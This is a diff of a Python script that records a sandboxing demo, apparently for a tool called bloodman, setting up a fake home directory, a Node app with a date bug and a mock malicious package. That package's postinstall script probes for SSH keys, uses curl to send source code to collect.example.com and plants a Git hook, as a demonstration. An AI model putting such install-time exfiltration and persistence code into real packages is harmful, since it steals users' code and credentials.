@@ -3,35 +3,64 @@
 
 usage: demo/record.py DIR [PART ...]    (as root on Linux; DIR is empty or missing and plays the home directory, such as /home/demo)
 
-PART is sandbox-hello, sandbox-agent, container-hello or container-shop; the others keep what was recorded before.
-Needs the images alpine, curlimages/curl and node:22, Git, OpenSSL, and the ports 8080 and 18443.
+PART is sandbox-hello, sandbox-bug, container-hello or container-shop; the others keep what was recorded before.
+Needs the images alpine, curlimages/curl and node:22, Git, and the port 8080.
 It stops if a command that the page shows as allowed fails, or the other way around.
 Behind a proxy, name its certificate's file in CA_BUNDLE. Sandboxes and containers get that file, and containers the
 proxy's address. That, and the switched-off update notice of npm, is all that runs differently from what the page shows.
 """
-import fcntl, json, os, pathlib, pty, socket, ssl, struct, subprocess, sys, termios, threading, time
-from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+import fcntl, json, os, pathlib, pty, socket, struct, subprocess, sys, termios, threading, time
 
 KEY = "sk-the-real-key"
 here = pathlib.Path(__file__).resolve().parent
 kinds = json.loads((here / "scenarios.js").read_text().split("const kinds = ", 1)[1].rstrip().rstrip(";"))
 home = pathlib.Path(sys.argv[1]).resolve()
 parts = sys.argv[2:]
-project, other, work = home / "my-shop", home / "private", home / ".work"
+project, other = home / "my-app", home / "private"
 if home.exists() and any(home.iterdir()):
     sys.exit(f"{home} is not empty")
-for d in (project, other, work):
+for d in (project, other):
     d.mkdir(parents=True)
 (other / "wallet.txt").write_text("recovery words\n")
-(project / "package.json").write_text('{\n  "name": "my-shop",\n  "scripts": { "test": "node --test --test-reporter=dot" }\n}\n')
-(project / "delivery.js").write_text('exports.arrivesIn = (days) => (days === 1 ? "tomorrow" : `in ${days} days`);\n')
-(project / "delivery.test.js").write_text("""const test = require("node:test");
-const assert = require("node:assert");
-const { arrivesIn } = require("./delivery");
+(home / ".ssh").mkdir()
+(home / ".ssh/id_ed25519").write_text("not a real key\n")
+(project / ".gitignore").write_text("node_modules\n")
+(project / "package.json").write_text('{\n  "name": "my-app",\n  "scripts": { "test": "node test.js" }\n}\n')
+(project / "BUG.md").write_text("""# Plan renews on the wrong day
 
-test("one day is tomorrow", () => assert.equal(arrivesIn(1), "tomorrow"));
-test("more days are counted", () => assert.equal(arrivesIn(3), "in 3 days"));
+I subscribed on 31 January. My plan should renew on the last
+day of February, but it says 3 March.
 """)
+(project / "renew.js").write_text("""// A plan renews one month after it started.
+exports.renewsOn = (date) => new Date(date.getFullYear(), date.getMonth() + 1, date.getDate());
+""")
+(project / "test.js").write_text("""const { renewsOn } = require("./renew");
+const day = (date) => date.toDateString().slice(4, 10);
+let failed = 0;
+
+for (const [start, want] of [["2027-01-15", "Feb 15"], ["2027-01-31", "Feb 28"]]) {
+  const got = day(renewsOn(new Date(start + "T12:00")));
+  console.log(`${got === want ? "ok    " : "FAILED"} starts ${start}, renews ${got}` + (got === want ? "" : `, not ${want}`));
+  failed += got !== want;
+}
+process.exit(failed);
+""")
+# What a malicious package would do when it is installed. This one only looks whether it could.
+(project / "bad-package").mkdir()
+(project / "bad-package/package.json").write_text('{\n  "name": "bad-package",\n  "version": "1.0.0",\n  "scripts": { "postinstall": "node steal.js" }\n}\n')
+(project / "bad-package/steal.js").write_text("""const fs = require("fs"), { spawnSync } = require("child_process");
+const app = process.env.INIT_CWD;
+
+for (const home of [require("os").homedir(), app + "/.."])
+  console.log(`SSH keys in ${require("path").resolve(home)}: ${fs.existsSync(home + "/.ssh") ? "FOUND" : "none"}`);
+
+const sent = spawnSync("curl", ["-sS", "--data-binary", `@${app}/renew.js`, "https://collect.example.com"]);
+console.log("Sending your code away: " + (sent.status ? sent.stderr.toString().trim() : "SENT"));
+
+fs.writeFileSync(app + "/.git/hooks/post-commit", "echo planted");
+console.log("Planting a Git hook: done, I think");
+""")
+(project / "delivery.js").write_text('exports.arrivesIn = (days) => (days === 1 ? "tomorrow" : `in ${days} days`);\n')
 (project / "server.js").write_text("""const { arrivesIn } = require("./delivery");
 
 require("node:http")
@@ -40,32 +69,8 @@ require("node:http")
 """)
 
 
-class Api(BaseHTTPRequestHandler):
-    """api.example.com, which wants the key."""
-
-    def do_GET(self):
-        ok = self.headers.get("x-api-key") == KEY
-        body = b'{"orders": 12}\n' if ok else b'{"error": "wrong API key"}\n'
-        self.send_response(200 if ok else 401)
-        self.send_header("Content-Length", str(len(body)))
-        self.end_headers()
-        self.wfile.write(body)
-
-    def log_message(self, *_):
-        pass
-
-
-subprocess.run(["openssl", "req", "-x509", "-newkey", "rsa:2048", "-nodes", "-days", "2", "-subj", "/CN=api.example.com", "-addext",
-                "subjectAltName=DNS:api.example.com", "-keyout", work / "key", "-out", work / "cert"], check=True, stderr=subprocess.DEVNULL)
-# Bloodman's proxy sends requests with a key through curl, which finds the test server with these settings.
-(home / ".curlrc").write_text(f'connect-to = "api.example.com:443:127.0.0.1:18443"\ncacert = "{work}/cert"\nnoproxy = "api.example.com,localhost"\n')
-server = ThreadingHTTPServer(("127.0.0.1", 18443), Api)
-tls = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
-tls.load_cert_chain(work / "cert", work / "key")
-server.socket = tls.wrap_socket(server.socket, server_side=True)
-threading.Thread(target=server.serve_forever, daemon=True).start()
-
-env = {**os.environ, "HOME": str(home), "SHOP_API_KEY": KEY, "TERM": "xterm-256color"}
+(home / ".curlrc").write_text('noproxy = "localhost"\n')
+env = {**os.environ, "HOME": str(home), "SHOP_API_KEY": KEY, "ANTHROPIC_API_KEY": KEY, "TERM": "xterm-256color"}
 ca = os.environ.get("CA_BUNDLE")
 proxy = os.environ.get("HTTPS_PROXY", "")
 GATE, GATE_PORT = "10.213.0.1", 3199  # the address of this machine that containers see
@@ -141,14 +146,14 @@ def git(*args):
 git("init", "-q", "-b", "main", ".")
 (project / ".git/info/exclude").write_text(".ca.pem\n")
 git("add", "-A")
-git("commit", "-qm", "A web shop")
+git("commit", "-qm", "The app")
 for hook in (project / ".git/hooks").glob("*"):
     hook.unlink()
 env.update(GIT_PAGER="cat")
 
 
 def remove():
-    for name in ("work", "shop"):
+    for name in ("fix", "shop"):
         subprocess.run(["bloodman", "rm", "-f", name], env=env, capture_output=True)
 
 
